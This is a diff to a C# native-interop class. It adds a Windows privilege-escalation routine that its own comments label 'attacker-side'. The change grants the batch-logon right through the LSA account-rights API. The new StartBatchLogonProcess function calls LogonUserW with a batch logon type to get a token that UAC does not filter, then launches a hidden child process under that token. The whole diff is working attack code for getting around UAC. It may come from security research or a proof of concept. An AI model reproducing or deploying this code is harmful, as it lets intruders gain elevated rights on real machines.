@@ -26,6 +26,11 @@ internal static class Native
         "SeIncreaseQuotaPrivilege"
     };
 
+    // Logon rights are stored through the same LSA account-rights API. The
+    // batch-logon right lets the attacker's own process obtain a non-interactive
+    // (non-UAC-filtered) token for its own account with LogonUser(BATCH).
+    public static readonly string[] LogonRights = { "SeBatchLogonRight" };
+
     // ------------------------------------------------------------------ LSA
 
     [StructLayout(LayoutKind.Sequential)]
@@ -95,7 +100,7 @@ internal static class Native
                 return false;
             }
 
-            string[] rights = PrivilegeRights;
+            string[] rights = PrivilegeRights.Concat(LogonRights).ToArray();
             var lsa = new LSA_UNICODE_STRING[rights.Length];
             buffers = new IntPtr[rights.Length];
             for (int i = 0; i < rights.Length; i++)
@@ -466,6 +471,60 @@ internal static class Native
             if (hDup != IntPtr.Zero) CloseHandle(hDup);
             if (hToken != IntPtr.Zero) CloseHandle(hToken);
             if (hProc != IntPtr.Zero) CloseHandle(hProc);
+        }
+    }
+
+    // ---------------------------------------------- non-interactive logon
+
+    [DllImport("advapi32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
+    private static extern bool LogonUserW(string lpszUsername, string? lpszDomain, string lpszPassword,
+        int dwLogonType, int dwLogonProvider, out IntPtr phToken);
+
+    /// <summary>
+    /// Attacker-side: create an unfiltered LOGON32_LOGON_BATCH token for the
+    /// attacker's own account (UAC only filters interactive logon types), then
+    /// start a child of this same program with that primary token. The caller
+    /// needs SeAssignPrimaryToken + SeIncreaseQuota (both survive UAC filtering).
+    /// </summary>
+    public static bool StartBatchLogonProcess(string username, string password, string exe, string args,
+        int waitMs, out int pid, out string detail)
+    {
+        pid = 0;
+        detail = string.Empty;
+        IntPtr token = IntPtr.Zero;
+        try
+        {
+            bool assign = EnablePrivilege("SeAssignPrimaryTokenPrivilege");
+            bool quota = EnablePrivilege("SeIncreaseQuotaPrivilege");
+            if (!LogonUserW(username, null, password, 4, 0, out token))
+            {
+                detail = $"LogonUser(LOGON32_LOGON_BATCH) err={Marshal.GetLastWin32Error()}";
+                return false;
+            }
+            var si = new STARTUPINFO { cb = Marshal.SizeOf<STARTUPINFO>() };
+            string cmd = "\"" + exe + "\" " + args;
+            bool ok = CreateProcessAsUserW(token, exe, cmd, IntPtr.Zero, IntPtr.Zero, false,
+                CREATE_NO_WINDOW, IntPtr.Zero, null, ref si, out PROCESS_INFORMATION pi);
+            if (!ok)
+            {
+                detail = $"CreateProcessAsUserW err={Marshal.GetLastWin32Error()} assignEnabled={assign} quotaEnabled={quota}";
+                return false;
+            }
+            pid = pi.dwProcessId;
+            CloseHandle(pi.hThread);
+            WaitForSingleObject(pi.hProcess, (uint)waitMs);
+            CloseHandle(pi.hProcess);
+            detail = $"LogonUser(LOGON32_LOGON_BATCH) ok assignEnabled={assign} quotaEnabled={quota} childPid={pid}";
+            return true;
+        }
+        catch (Exception ex)
+        {
+            detail = ex.GetType().Name + ": " + ex.Message;
+            return false;
+        }
+        finally
+        {
+            if (token != IntPtr.Zero) CloseHandle(token);
         }
     }
 }
